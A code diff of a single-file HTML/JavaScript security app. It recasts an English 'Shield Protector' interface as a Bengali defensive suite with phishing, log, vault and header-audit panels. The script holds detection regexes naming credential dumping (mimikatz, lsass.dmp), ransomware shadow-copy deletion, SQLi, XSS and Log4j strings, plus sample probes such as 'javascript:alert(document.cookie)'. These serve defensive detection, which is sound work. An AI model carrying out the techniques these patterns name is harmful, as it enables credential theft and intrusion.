@@ -1,663 +1,562 @@
 <!DOCTYPE html>
-<html lang="en" dir="ltr" data-theme="dark" data-accent="blue">
+<html lang="bn" data-theme="dark">
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Cyber Security Intelligent Shield Protector — Ultimate v7</title>
-  <meta name="referrer" content="strict-origin-when-cross-origin" />
+  <title>সুরক্ষা শিল্ড আল্টিমেট (Compare Ultimate) — ডিফেন্সিভ সাইবার স্যুট</title>
+  <meta name="description" content="সুরক্ষা শিল্ড প্রো ও আল্টিমেট ডিটেকশন ইঞ্জিনের সমন্বয়ে ফিক্সড সিঙ্গেল-ফাইল সাইবার নিরাপত্তা স্যুট।" />
+  <script src="https://cdn.tailwindcss.com"></script>
   <style>
-    :root,[data-theme="dark"]{--bg:#070b14;--bg2:#0d1526;--card:#111c33;--border:#1e2d4a;--text:#e2e8f0;--muted:#94a3b8;--ok:#10b981;--warn:#f59e0b;--bad:#ef4444}
-    [data-theme="light"]{--bg:#f1f5f9;--bg2:#e2e8f0;--card:#ffffff;--border:#cbd5e1;--text:#0f172a;--muted:#475569;--ok:#059669;--warn:#d97706;--bad:#dc2626}
-    :root,[data-accent="blue"]{--pri:#3b82f6}
-    [data-accent="cyan"]{--pri:#06b6d4}
-    [data-accent="emerald"]{--pri:#10b981}
-    [data-accent="violet"]{--pri:#8b5cf6}
-    *{box-sizing:border-box;margin:0;padding:0;font-family:system-ui,-apple-system,Segoe UI,Roboto,sans-serif}
-    body{background:var(--bg);color:var(--text);min-height:100vh}
-    body.compact .panel,body.compact .card{padding:12px}
-    .mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace}
-
-    /* Auth Gate */
-    #authGate{min-height:100vh;display:grid;place-items:center;padding:18px;background:radial-gradient(circle at top,rgba(59,130,246,.16),transparent 55%)}
-    .auth-card{width:100%;max-width:440px;background:var(--card);border:1px solid var(--border);border-radius:18px;padding:24px;box-shadow:0 20px 50px rgba(0,0,0,.35)}
-    .g-btn{width:100%;display:flex;align-items:center;justify-content:center;gap:10px;background:#fff;color:#0f172a;border:1px solid #cbd5e1;border-radius:10px;padding:11px 14px;font-weight:700;cursor:pointer;margin:10px 0}
-    .divider{display:flex;align-items:center;gap:10px;color:var(--muted);font-size:.8rem;margin:12px 0}
-    .divider::before,.divider::after{content:"";flex:1;height:1px;background:var(--border)}
-
-    /* App Shell */
-    #appShell{display:none;padding-bottom:64px}
-    header{position:sticky;top:0;z-index:40;background:var(--bg2);border-bottom:1px solid var(--border);padding:12px 16px;display:flex;flex-wrap:wrap;justify-content:space-between;align-items:center;gap:10px}
-    .net-dot{width:9px;height:9px;border-radius:50%;display:inline-block;background:var(--ok);margin-right:6px}
-    nav{display:flex;overflow-x:auto;gap:6px;padding:10px 14px;background:var(--bg2);border-bottom:1px solid var(--border);scrollbar-width:none}
-    nav::-webkit-scrollbar{display:none}
-    nav button{white-space:nowrap;background:transparent;color:var(--muted);border:1px solid transparent;padding:7px 12px;border-radius:9px;cursor:pointer;font-weight:600;font-size:.84rem}
-    nav button.active{color:#fff;background:var(--pri);border-color:var(--pri)}
-    main{max-width:1160px;margin:16px auto;padding:0 14px}
-    .panel{display:none;background:var(--card);border:1px solid var(--border);border-radius:16px;padding:18px}
-    .panel.active{display:block}
-    .panel-top{display:flex;flex-wrap:wrap;justify-content:space-between;align-items:center;gap:8px;margin-bottom:12px;padding-bottom:10px;border-bottom:1px solid var(--border)}
-    .panel-actions{display:flex;gap:6px;align-items:center}
-    .grid2{display:grid;grid-template-columns:repeat(auto-fit,minmax(275px,1fr));gap:14px}
-    .grid4{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:12px;margin-bottom:14px}
-    .stat{background:var(--bg);border:1px solid var(--border);border-radius:12px;padding:14px;text-align:center}
-    .stat .n{font-size:1.5rem;font-weight:800;color:var(--pri)}
-    input,textarea,select{width:100%;background:var(--bg);color:var(--text);border:1px solid var(--border);border-radius:10px;padding:10px 12px;margin:6px 0 10px;font-size:.92rem;outline:none}
-    textarea{min-height:105px;resize:vertical}
-    .row{display:flex;flex-wrap:wrap;gap:8px;margin:8px 0}
-    button.btn,label.btn{background:var(--pri);color:#fff;border:none;border-radius:10px;padding:9px 14px;font-weight:700;cursor:pointer;font-size:.86rem;display:inline-flex;align-items:center;gap:6px}
-    button.sec,label.sec{background:transparent;color:var(--text);border:1px solid var(--border)}
-    button.bad{background:var(--bad);color:#fff}
-    button.sm,label.sm{padding:6px 10px;font-size:.8rem}
-    .box{background:var(--bg);border:1px solid var(--border);border-radius:12px;padding:12px;margin-top:10px;font-size:.88rem}
-    .pill{display:inline-block;padding:2px 9px;border-radius:99px;font-size:.74rem;font-weight:700}
-    .ok{background:rgba(16,185,129,.16);color:var(--ok)} .warn{background:rgba(245,158,11,.16);color:var(--warn)} .bad{background:rgba(239,68,68,.16);color:var(--bad)}
-    table{width:100%;border-collapse:collapse;font-size:.83rem;margin-top:8px}
-    th,td{padding:8px;border-bottom:1px solid var(--border);text-align:left;vertical-align:top}
-    .cmd-bar{display:flex;gap:8px;margin-bottom:12px}
-    .cmd-bar input{margin:0;flex:1}
+    :root, [data-theme="dark"] {
+      --background: #0f172a; --foreground: #f8fafc; --card: #1e293b; --border: #334155;
+      --card-border: #334155; --muted-foreground: #94a3b8; --primary: #3b82f6;
+      --primary-foreground: #ffffff; --success: #22c55e; --warning: #f59e0b; --error: #ef4444;
+    }
+    [data-theme="light"] {
+      --background: #f1f5f9; --foreground: #0f172a; --card: #ffffff; --border: #cbd5e1;
+      --card-border: #e2e8f0; --muted-foreground: #475569; --primary: #2563eb;
+      --primary-foreground: #ffffff; --success: #16a34a; --warning: #d97706; --error: #dc2626;
+    }
+    html, body { min-height: 100%; transition: background-color .2s ease, color .2s ease; }
+    .tab-btn { border-bottom: 2px solid transparent; transition: .15s ease; }
+    .tab-btn[aria-selected="true"] { color: var(--primary); border-bottom-color: var(--primary); font-weight: 600; }
+    .panel-anim { animation: panelIn .18s ease-out; }
+    @keyframes panelIn { from { opacity: 0; transform: translateY(4px); } to { opacity: 1; transform: translateY(0); } }
+    .badge-safe { background: color-mix(in srgb, var(--success) 15%, transparent); color: var(--success); border: 1px solid color-mix(in srgb, var(--success) 30%, transparent); }
+    .badge-warn { background: color-mix(in srgb, var(--warning) 16%, transparent); color: var(--warning); border: 1px solid color-mix(in srgb, var(--warning) 35%, transparent); }
+    .badge-danger { background: color-mix(in srgb, var(--error) 15%, transparent); color: var(--error); border: 1px solid color-mix(in srgb, var(--error) 35%, transparent); }
+    .badge-info { background: color-mix(in srgb, var(--primary) 13%, transparent); color: var(--primary); border: 1px solid color-mix(in srgb, var(--primary) 28%, transparent); }
+    .card-surface { background: var(--card); border: 1px solid var(--border); }
+    .sub-surface { background: color-mix(in srgb, var(--foreground) 4%, transparent); border: 1px solid var(--card-border); }
+    .input-base { background: var(--background); color: var(--foreground); border: 1px solid var(--border); }
+    .input-base:focus { outline: none; border-color: var(--primary); box-shadow: 0 0 0 2px color-mix(in srgb, var(--primary) 22%, transparent); }
+    .btn-primary { background: var(--primary); color: var(--primary-foreground); }
+    .btn-secondary { background: color-mix(in srgb, var(--foreground) 6%, transparent); color: var(--foreground); border: 1px solid var(--border); }
+    .mono-scroll { font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace; }
+    .no-scrollbar::-webkit-scrollbar { display: none; }
+    .no-scrollbar { -ms-overflow-style: none; scrollbar-width: none; }
   </style>
 </head>
-<body>
-
-<!-- ENTRY LOGIN GATE -->
-<section id="authGate">
-  <div class="auth-card">
-    <div style="display:flex;justify-content:space-between;align-items:center;gap:8px;">
-      <div>
-        <div style="font-size:1.15rem;font-weight:800;">🛡️ Shield Protector v7</div>
-        <div style="font-size:.8rem;color:var(--muted);" id="gateSub">Sign in or create an account to continue</div>
+<body class="bg-[var(--background)] text-[var(--foreground)] antialiased m-0 p-0">
+  <div class="min-h-screen flex flex-col">
+    <header class="sticky top-0 z-30 border-b border-[var(--border)] bg-[var(--card)]">
+      <div class="max-w-6xl mx-auto px-4 sm:px-6">
+        <div class="flex items-center justify-between gap-2 py-3">
+          <div class="flex items-center gap-3 min-w-0">
+            <div class="shrink-0 w-9 h-9 rounded-lg flex items-center justify-center badge-info font-bold">🛡️</div>
+            <div class="min-w-0">
+              <div class="font-semibold text-base truncate flex items-center gap-1.5">
+                সুরক্ষা শিল্ড <span class="badge-info text-[10px] px-1.5 py-0.5 rounded font-semibold">COMPARE ULTIMATE</span>
+              </div>
+              <div class="text-xs text-[var(--muted-foreground)] truncate">বাংলা UX + অ্যাডভান্সড অ্যাটাক/ম্যালওয়্যার/সিক্রেট ইঞ্জিন</div>
+            </div>
+          </div>
+          <div class="flex items-center gap-2 shrink-0">
+            <button id="theme-toggle-btn" type="button" class="btn-secondary px-2.5 py-1.5 rounded-lg text-xs">☀️ লাইট</button>
+            <button id="header-score-btn" type="button" class="btn-secondary px-3 py-1.5 rounded-lg text-xs">
+              স্কোর: <span id="header-score-val" class="font-semibold text-[var(--primary)]">০%</span>
+            </button>
+          </div>
+        </div>
+        <nav aria-label="মডিউলসমূহ" class="flex gap-1 overflow-x-auto no-scrollbar -mb-px">
+          <button type="button" role="tab" aria-selected="true" data-tab="overview" class="tab-btn whitespace-nowrap px-3.5 py-2.5 text-sm text-[var(--muted-foreground)]">হোম</button>
+          <button type="button" role="tab" aria-selected="false" data-tab="phishing" class="tab-btn whitespace-nowrap px-3.5 py-2.5 text-sm text-[var(--muted-foreground)]">ফিশিং ও AI</button>
+          <button type="button" role="tab" aria-selected="false" data-tab="logs" class="tab-btn whitespace-nowrap px-3.5 py-2.5 text-sm text-[var(--muted-foreground)]">লগ ও অ্যাটাক</button>
+          <button type="button" role="tab" aria-selected="false" data-tab="guard" class="tab-btn whitespace-nowrap px-3.5 py-2.5 text-sm text-[var(--muted-foreground)]">ভল্ট, কোড ও হেডার</button>
+          <button type="button" role="tab" aria-selected="false" data-tab="awareness" class="tab-btn whitespace-nowrap px-3.5 py-2.5 text-sm text-[var(--muted-foreground)]">চেকলিস্ট ও কুইজ</button>
+        </nav>
       </div>
-      <select id="gateLang" style="width:auto;margin:0;padding:6px 10px;font-size:.84rem;">
-        <option value="en">English</option>
-        <option value="bn">বাংলা</option>
-        <option value="ar">العربية</option>
-      </select>
-    </div>
+    </header>
 
-    <button class="g-btn" id="googleSignInBtn"><span>G</span><span id="googleBtnText">Continue with Google Account</span></button>
-    <div class="divider">OR</div>
-    <div class="row" style="margin-top:0;">
-      <button class="btn sec" style="flex:1" id="modeLoginBtn">Sign In</button>
-      <button class="btn sec" style="flex:1" id="modeCreateBtn">Create Account</button>
-    </div>
-    <input id="authName" type="text" placeholder="Full name (for new account)" style="display:none;" />
-    <input id="authEmail" type="email" placeholder="Email address" />
-    <input id="authPass" type="password" placeholder="Password (8+ chars)" />
-    <button class="btn" style="width:100%" id="authSubmitBtn">Sign In</button>
-    <div id="gateMsg" class="box" style="display:none;"></div>
+    <div id="toast" role="status" aria-live="polite" class="fixed bottom-4 right-4 z-50 hidden px-4 py-2.5 rounded-lg text-xs font-medium shadow-lg" style="background: var(--foreground); color: var(--background);"></div>
+
+    <main class="flex-1 max-w-6xl w-full mx-auto px-4 sm:px-6 py-6 space-y-6">
+      <!-- OVERVIEW -->
+      <section id="panel-overview" class="panel-anim space-y-5">
+        <div class="card-surface rounded-xl p-5 sm:p-6 flex flex-col md:flex-row md:items-center justify-between gap-4">
+          <div class="space-y-1.5 max-w-2xl">
+            <h1 class="text-xl sm:text-2xl font-bold">সুরক্ষা শিল্ড Compare Ultimate</h1>
+            <p class="text-sm text-[var(--muted-foreground)]">আগের সুরক্ষা শিল্ড প্রো-এর পরিচ্ছন্ন বাংলা অভিজ্ঞতার সাথে Ransomware, Infostealer, SQLi, XSS, Secret/Magic-Byte স্ক্যান, CSP অডিট ও AES-GCM ভল্ট যুক্ত করা হয়েছে।</p>
+          </div>
+          <div class="sub-surface rounded-xl p-4 min-w-[210px] space-y-2">
+            <div class="flex justify-between text-xs">
+              <span class="text-[var(--muted-foreground)]">সুরক্ষা অগ্রগতি</span>
+              <span id="ov-checklist-pct" class="font-semibold text-[var(--primary)]">০%</span>
+            </div>
+            <div class="w-full h-2 rounded-full bg-slate-700/40 overflow-hidden">
+              <div id="ov-checklist-bar" class="h-full rounded-full bg-[var(--primary)] transition-all" style="width:0%"></div>
+            </div>
+            <div class="text-xs text-[var(--muted-foreground)]"><span id="ov-checklist-done">০</span> / ১২ ধাপ সম্পন্ন</div>
+          </div>
+        </div>
+
+        <div class="grid grid-cols-1 sm:grid-cols-2 gap-4">
+          <button type="button" data-goto="phishing" class="card-surface rounded-xl p-5 text-left space-y-2 hover:border-[var(--primary)]">
+            <div class="font-semibold text-base">🎣 ফিশিং, স্ক্যাম ও Intent AI</div>
+            <p class="text-xs text-[var(--muted-foreground)]">URL, SMS/OTP স্ক্যাম, Punycode ও মনের ভাব বুঝে রিকমেন্ডেড টুলে নেভিগেশন।</p>
+          </button>
+          <button type="button" data-goto="logs" class="card-surface rounded-xl p-5 text-left space-y-2 hover:border-[var(--primary)]">
+            <div class="font-semibold text-base">🦠 লগ, ম্যালওয়্যার ও অ্যাটাক ইঞ্জিন</div>
+            <p class="text-xs text-[var(--muted-foreground)]">WannaCry/LockBit, RedLine/Lumma, SQLi, XSS, Log4j, কাস্টম Safe Regex রুল, JSON/CSV ও UFW ব্লক।</p>
+          </button>
+          <button type="button" data-goto="guard" class="card-surface rounded-xl p-5 text-left space-y-2 hover:border-[var(--primary)]">
+            <div class="font-semibold text-base">🔐 AES-GCM ভল্ট, কোড ও CSP অডিট</div>
+            <p class="text-xs text-[var(--muted-foreground)]">পাসওয়ার্ড জেনারেটর, API Key/Magic-Byte স্ক্যান, HTTP Header চেকার ও Backup/Restore।</p>
+          </button>
+          <button type="button" data-goto="awareness" class="card-surface rounded-xl p-5 text-left space-y-2 hover:border-[var(--primary)]">
+            <div class="font-semibold text-base">🎓 চেকলিস্ট, কুইজ ও Worker হুক</div>
+            <p class="text-xs text-[var(--muted-foreground)]">১২-ধাপের চেকলিস্ট, ৮টি কুইজ এবং Cloudflare Worker URL সংরক্ষণ।</p>
+          </button>
+        </div>
+      </section>
+
+      <!-- PHISHING & AI -->
+      <section id="panel-phishing" class="panel-anim hidden space-y-5">
+        <div class="card-surface rounded-xl p-5 sm:p-6 space-y-4">
+          <div class="flex flex-wrap items-center justify-between gap-2">
+            <h2 class="text-lg font-semibold">ফিশিং ও AI ইন্টেন্ট চেকার</h2>
+            <div class="flex gap-1.5">
+              <button type="button" id="phish-mode-url" class="btn-primary px-3 py-1.5 rounded-lg text-xs font-medium">URL</button>
+              <button type="button" id="phish-mode-msg" class="btn-secondary px-3 py-1.5 rounded-lg text-xs">মেসেজ / AI</button>
+            </div>
+          </div>
+
+          <div id="phish-url-box" class="space-y-2">
+            <div class="relative">
+              <input id="phish-url-input" type="text" placeholder="https://bka5h-verify.xyz/login বা javascript:..." class="input-base w-full rounded-lg px-3.5 py-2.5 pr-16 text-sm mono-scroll" />
+              <button type="button" data-clear="phish-url-input" class="absolute right-2 top-1/2 -translate-y-1/2 btn-secondary px-2 py-1 rounded text-xs">✕</button>
+            </div>
+            <div class="flex flex-wrap gap-2 text-xs">
+              <button id="phish-url-scan" type="button" class="btn-primary px-4 py-2 rounded-lg font-medium">স্ক্যান করুন</button>
+              <button type="button" data-sample-url="http://bkash-kyc-update.verify-account.xyz/login?otp=1" class="btn-secondary px-2.5 py-1.5 rounded-lg">নকল বিকাশ</button>
+              <button type="button" data-sample-url="javascript:alert(document.cookie)" class="btn-secondary px-2.5 py-1.5 rounded-lg">JS প্রোটোকল</button>
+              <button type="button" data-sample-url="https://www.bkash.com/en/app" class="btn-secondary px-2.5 py-1.5 rounded-lg">নিরাপদ</button>
+            </div>
+          </div>
+
+          <div id="phish-msg-box" class="hidden space-y-2">
+            <div class="relative">
+              <textarea id="phish-msg-input" rows="4" placeholder="SMS, লগ বা মনের ভাব লিখুন (যেমন: ওটিপি লিংক পেয়েছি, sqlmap চালাব?)..." class="input-base w-full rounded-lg px-3.5 py-2.5 pr-12 text-sm"></textarea>
+              <button type="button" data-clear="phish-msg-input" class="absolute top-2 right-2 btn-secondary px-2 py-1 rounded text-xs">✕</button>
+            </div>
+            <div class="flex flex-wrap gap-2 text-xs">
+              <button id="phish-msg-scan" type="button" class="btn-primary px-4 py-2 rounded-lg font-medium">AI বিশ্লেষণ</button>
+              <button type="button" data-sample-msg="bkash" class="btn-secondary px-2.5 py-1.5 rounded-lg">বিকাশ স্ক্যাম</button>
+              <button type="button" data-sample-msg="lottery" class="btn-secondary px-2.5 py-1.5 rounded-lg">লটারি</button>
+            </div>
+          </div>
+        </div>
+
+        <div id="phish-result" class="hidden card-surface rounded-xl p-5 space-y-3">
+          <div class="flex items-center justify-between gap-2">
+            <div><span id="phish-badge" class="px-2.5 py-0.5 rounded-full text-xs font-semibold mr-2">—</span><strong id="phish-verdict-title">—</strong></div>
+            <div class="text-lg font-bold"><span id="phish-score">0</span>/100</div>
+          </div>
+          <div id="phish-target" class="text-xs text-[var(--muted-foreground)] mono-scroll break-all"></div>
+          <div class="grid grid-cols-1 md:grid-cols-2 gap-3 text-xs">
+            <ul id="phish-reasons" class="space-y-1.5"></ul>
+            <ul id="phish-actions" class="space-y-1.5"></ul>
+          </div>
+          <div class="flex justify-between items-center text-xs pt-2 border-t border-[var(--border)]">
+            <span id="phish-meta" class="text-[var(--muted-foreground)]"></span>
+            <button id="phish-copy-report" type="button" class="btn-secondary px-3 py-1.5 rounded-lg">রিপোর্ট কপি</button>
+          </div>
+        </div>
+
+        <div class="card-surface rounded-xl p-5 space-y-2">
+          <div class="flex justify-between items-center">
+            <h3 class="text-sm font-semibold">সাম্প্রতিক হিস্ট্রি</h3>
+            <button id="phish-clear-hist" type="button" class="text-xs text-[var(--muted-foreground)]">মুছুন</button>
+          </div>
+          <div id="phish-history" class="text-xs text-[var(--muted-foreground)]">এখনো কোনো স্ক্যান নেই।</div>
+        </div>
+      </section>
+
+      <!-- LOGS & ATTACK ENGINE -->
+      <section id="panel-logs" class="panel-anim hidden space-y-5">
+        <div class="card-surface rounded-xl p-5 sm:p-6 space-y-4">
+          <div class="flex flex-wrap items-center justify-between gap-2">
+            <h2 class="text-lg font-semibold">লগ, ম্যালওয়্যার ও অ্যাটাক ডিটেক্টর</h2>
+            <div class="flex flex-wrap gap-2 text-xs">
+              <button type="button" data-log-sample="attack" class="btn-secondary px-3 py-1.5 rounded-lg">মাল্টি-অ্যাটাক উদাহরণ</button>
+              <button type="button" data-log-sample="clean" class="btn-secondary px-3 py-1.5 rounded-lg">স্বাভাবিক লগ</button>
+            </div>
+          </div>
+          <div class="relative">
+            <textarea id="log-input" rows="5" placeholder="লগ, র‍্যানসমওয়্যার নোট, SQLi/XSS পেলোড বা IOC পেস্ট করুন..." class="input-base w-full rounded-lg px-3.5 py-2.5 pr-12 text-xs mono-scroll"></textarea>
+            <button type="button" data-clear="log-input" class="absolute top-2 right-2 btn-secondary px-2 py-1 rounded text-xs">✕</button>
+          </div>
+          <div class="flex flex-wrap items-center justify-between gap-2">
+            <div class="flex flex-wrap gap-2 text-xs">
+              <button id="log-analyze-btn" type="button" class="btn-primary px-4 py-2 rounded-lg font-medium">বিশ্লেষণ করুন</button>
+              <button id="log-export-json" type="button" class="btn-secondary px-3 py-2 rounded-lg">JSON</button>
+              <button id="log-export-csv" type="button" class="btn-secondary px-3 py-2 rounded-lg">Safe CSV</button>
+            </div>
+            <input id="log-filter" type="text" placeholder="IP/অ্যাটাক ফিল্টার..." class="input-base rounded-lg px-3 py-1.5 text-xs w-full sm:w-52" />
+          </div>
+        </div>
+
+        <div class="grid grid-cols-2 sm:grid-cols-4 gap-3">
+          <div class="card-surface rounded-xl p-4"><div class="text-xs text-[var(--muted-foreground)]">লাইন</div><div id="log-total" class="text-xl font-bold mt-1">০</div></div>
+          <div class="card-surface rounded-xl p-4"><div class="text-xs text-[var(--muted-foreground)]">অ্যালার্ট</div><div id="log-alerts" class="text-xl font-bold mt-1 text-[var(--error)]">০</div></div>
+          <div class="card-surface rounded-xl p-4"><div class="text-xs text-[var(--muted-foreground)]">IP</div><div id="log-ips" class="text-xl font-bold mt-1 text-[var(--warning)]">০</div></div>
+          <div class="card-surface rounded-xl p-4"><div class="text-xs text-[var(--muted-foreground)]">মাত্রা</div><div id="log-sev" class="text-xl font-bold mt-1">—</div></div>
+        </div>
+
+        <div class="card-surface rounded-xl p-5 space-y-3">
+          <div class="flex justify-between items-center gap-2">
+            <h3 class="text-sm font-semibold">শনাক্তকৃত অ্যাটাক ও ম্যালওয়্যার</h3>
+            <button id="log-copy-ufw" type="button" class="btn-secondary px-3 py-1.5 rounded-lg text-xs">UFW ব্লক কপি</button>
+          </div>
+          <div id="log-findings" class="text-xs text-[var(--muted-foreground)]">বিশ্লেষণের অপেক্ষায়।</div>
+        </div>
+
+        <div class="card-surface rounded-xl p-5 space-y-3">
+          <h3 class="text-sm font-semibold">কাস্টম Safe Regex রুল যোগ করুন</h3>
+          <div class="grid grid-cols-1 sm:grid-cols-2 gap-2">
+            <input id="rule-name" type="text" placeholder="রুল নাম (যেমন: Cobalt Strike)" class="input-base rounded-lg px-3 py-2 text-xs" />
+            <input id="rule-pat" type="text" placeholder="প্যাটার্ন (যেমন: cobalt|beacon)" class="input-base rounded-lg px-3 py-2 text-xs mono-scroll" />
+          </div>
+          <button id="rule-add-btn" type="button" class="btn-secondary px-3 py-1.5 rounded-lg text-xs">+ রুল যুক্ত করুন</button>
+          <div id="rule-list" class="flex flex-wrap gap-1.5 text-xs"></div>
+        </div>
+      </section>
+
+      <!-- VAULT, CODE & HEADERS -->
+      <section id="panel-guard" class="panel-anim hidden space-y-5">
+        <div class="grid grid-cols-1 lg:grid-cols-2 gap-5">
+          <div class="card-surface rounded-xl p-5 space-y-3">
+            <h2 class="text-base font-semibold">পাসওয়ার্ড ও AES-GCM ভল্ট</h2>
+            <input id="pwd-input" type="password" placeholder="পাসওয়ার্ড পরীক্ষা করুন..." class="input-base w-full rounded-lg px-3.5 py-2.5 text-sm mono-scroll" />
+            <div class="flex items-center justify-between text-xs"><span id="pwd-label">—</span><button id="pwd-gen-strong" type="button" class="btn-primary px-3 py-1.5 rounded-lg">শক্তিশালী তৈরি</button></div>
+            <div class="w-full h-2 rounded-full bg-slate-700/40 overflow-hidden"><div id="pwd-bar" class="h-full transition-all" style="width:0%"></div></div>
+            <hr class="border-[var(--border)]" />
+            <input id="vault-master" type="password" placeholder="Master Passphrase (ভল্ট)" class="input-base w-full rounded-lg px-3 py-2 text-xs" />
+            <div class="grid grid-cols-2 gap-2">
+              <input id="vault-site" type="text" placeholder="সাইট/অ্যাকাউন্ট" class="input-base rounded-lg px-3 py-2 text-xs" />
+              <input id="vault-secret" type="text" placeholder="সিক্রেট/পাসওয়ার্ড" class="input-base rounded-lg px-3 py-2 text-xs" />
+            </div>
+            <div class="flex flex-wrap gap-2 text-xs">
+              <button id="vault-save" type="button" class="btn-primary px-3 py-1.5 rounded-lg">Encrypt & Save</button>
+              <button id="vault-open" type="button" class="btn-secondary px-3 py-1.5 rounded-lg">Decrypt (20s Lock)</button>
+              <button id="vault-backup" type="button" class="btn-secondary px-3 py-1.5 rounded-lg">Backup JSON</button>
+            </div>
+            <div id="vault-out" class="sub-surface rounded-lg p-3 text-xs mono-scroll">ভল্ট লকড।</div>
+          </div>
+
+          <div class="card-surface rounded-xl p-5 space-y-3">
+            <h2 class="text-base font-semibold">কোড, Secret, Magic-Byte ও CSP অডিট</h2>
+            <input id="code-file" type="file" class="text-xs text-[var(--muted-foreground)]" />
+            <div class="relative">
+              <textarea id="code-input" rows="4" placeholder="কোড, API Key (ghp_, AIza...) বা HTTP Header পেস্ট করুন..." class="input-base w-full rounded-lg px-3 py-2 pr-10 text-xs mono-scroll"></textarea>
+              <button type="button" data-clear="code-input" class="absolute top-2 right-2 btn-secondary px-2 py-1 rounded text-xs">✕</button>
+            </div>
+            <div class="flex flex-wrap gap-2 text-xs">
+              <button id="code-scan-btn" type="button" class="btn-primary px-3.5 py-2 rounded-lg font-medium">কোড ও Secret স্ক্যান</button>
+              <button id="hdr-audit-btn" type="button" class="btn-secondary px-3.5 py-2 rounded-lg">CSP/Header অডিট</button>
+            </div>
+            <div id="code-results" class="sub-surface rounded-lg p-3 text-xs space-y-1.5">স্ক্যানের অপেক্ষায়।</div>
+          </div>
+        </div>
+      </section>
+
+      <!-- AWARENESS, QUIZ & WORKER -->
+      <section id="panel-awareness" class="panel-anim hidden space-y-5">
+        <div class="card-surface rounded-xl p-5 space-y-3">
+          <div class="flex justify-between items-center">
+            <h2 class="text-base font-semibold">১২-ধাপের সুরক্ষা চেকলিস্ট</h2>
+            <button id="checklist-reset" type="button" class="btn-secondary px-3 py-1 rounded-lg text-xs">রিসেট</button>
+          </div>
+          <div id="checklist-items" class="grid grid-cols-1 sm:grid-cols-2 gap-2 text-xs"></div>
+        </div>
+
+        <div class="card-surface rounded-xl p-5 space-y-3">
+          <h2 class="text-base font-semibold">Cloudflare Worker Hook (ঐচ্ছিক)</h2>
+          <div class="flex gap-2">
+            <input id="worker-url" type="text" placeholder="https://shield-api.yourname.workers.dev" class="input-base flex-1 rounded-lg px-3 py-2 text-xs mono-scroll" />
+            <button id="worker-save" type="button" class="btn-primary px-4 py-2 rounded-lg text-xs">সংরক্ষণ</button>
+          </div>
+        </div>
+
+        <div class="card-surface rounded-xl p-5 space-y-3">
+          <div class="flex justify-between items-center">
+            <h2 class="text-base font-semibold">কুইজ (৮টি প্রশ্ন)</h2>
+            <span id="quiz-score-badge" class="badge-info px-2.5 py-1 rounded-full text-xs font-semibold">স্কোর: ০ / ৮</span>
+          </div>
+          <div id="quiz-container" class="space-y-3"></div>
+        </div>
+      </section>
+    </main>
   </div>
-</section>
 
-<!-- MAIN APP -->
-<div id="appShell">
-  <header>
-    <div>
-      <b>Cyber Security Intelligent Shield Protector</b>
-      <div class="mono" style="font-size:.75rem;color:var(--muted)">
-        <span class="net-dot" id="netDot"></span><span id="netText">Online</span> • <span id="userLabel"></span>
-      </div>
-    </div>
-    <div class="row" style="margin:0">
-      <button class="btn sec sm" onclick="openTab('dash')">🏠 Home</button>
-      <select id="appLang" style="width:auto;margin:0;padding:6px 9px;font-size:.82rem;">
-        <option value="en">English</option><option value="bn">বাংলা</option><option value="ar">العربية</option>
-      </select>
-      <button class="btn sec sm" id="themeBtn">Theme</button>
-      <button class="btn bad sm" id="signOutBtn">Sign Out</button>
-    </div>
-  </header>
+  <script>
+    (function () {
+      const K = { theme: 'ss_theme', tab: 'ss_tab', chk: 'ss_chk', hist: 'ss_hist', rules: 'ss_rules', vault: 'ss_vault', worker: 'ss_worker' };
+      const $ = (id) => document.getElementById(id);
+      const esc = (s) => String(s ?? '').replace(/[&<>"']/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+      const bn = (n) => String(n).replace(/\d/g, (d) => '০১২৩৪৫৬৭৮৯'[d]);
+      const rd = (k, d) => { try { return JSON.parse(localStorage.getItem(k) || JSON.stringify(d)); } catch { return d; } };
+      const wr = (k, v) => { try { localStorage.setItem(k, JSON.stringify(v)); } catch {} };
+      const safeRegex = (p) => { try { return new RegExp(p, 'i'); } catch { return null; } };
+      const safeCsv = (v) => `"${(/^[=+\-@\t\r]/.test(String(v ?? '')) ? "'" + String(v ?? '') : String(v ?? '')).replace(/"/g, '""')}"`;
+      const downloadBlob = (name, mime, content) => {
+        const url = URL.createObjectURL(new Blob([content], { type: mime }));
+        const a = document.createElement('a'); a.href = url; a.download = name; a.click();
+        setTimeout(() => URL.revokeObjectURL(url), 1500);
+      };
 
-  <nav id="nav">
-    <button class="active" data-t="dash" data-i18n="dash">Dashboard</button>
-    <button data-t="ai" data-i18n="ai">AI Intent Lab</button>
-    <button data-t="servers" data-i18n="servers">Google & Dark Web</button>
-    <button data-t="malware" data-i18n="malware">Malware & Rules</button>
-    <button data-t="headers" data-i18n="headers">Header & CSP Audit</button>
-    <button data-t="phish" data-i18n="phish">Phishing & Logs</button>
-    <button data-t="quiz" data-i18n="quiz">Cyber Quiz</button>
-    <button data-t="vault" data-i18n="vault">Vault & Admin</button>
-    <button data-t="custom" data-i18n="custom">Customize</button>
-  </nav>
+      const BASE_THREATS = [
+        { name: 'Ransomware (WannaCry/LockBit)', sev: 'Critical', rx: /wannacry|wcry|lockbit|blackcat|vssadmin\s+delete/i },
+        { name: 'Credential Dump (Mimikatz)', sev: 'Critical', rx: /mimikatz|sekurlsa|lsass\.dmp/i },
+        { name: 'Infostealer/RAT (RedLine/Lumma)', sev: 'Critical', rx: /redline|lumma|stealer|asyncrat|quasar/i },
+        { name: 'Cryptominer (XMRig)', sev: 'High', rx: /xmrig|stratum\+tcp|coinhive/i },
+        { name: 'SSH Brute-Force', sev: 'High', rx: /failed password|authentication failure|invalid user/i },
+        { name: 'SQL Injection', sev: 'Critical', rx: /union\s+select|or\s+1=1|sqlmap/i },
+        { name: 'XSS / Script Probe', sev: 'High', rx: /<script|onerror\s*=|javascript:/i },
+        { name: 'Exploit (Log4j/RCE)', sev: 'Critical', rx: /\$\{jndi:|powershell\s+-enc|cmd\.exe/i },
+        { name: 'Path Traversal', sev: 'High', rx: /\.\.\/|\.\.\\/ }
+      ];
 
-  <main>
-    <div class="cmd-bar">
-      <input id="cmdInput" class="mono" placeholder="Quick jump / intent (e.g. 'phish', 'vault', 'header', 'dark web', 'esc')..." />
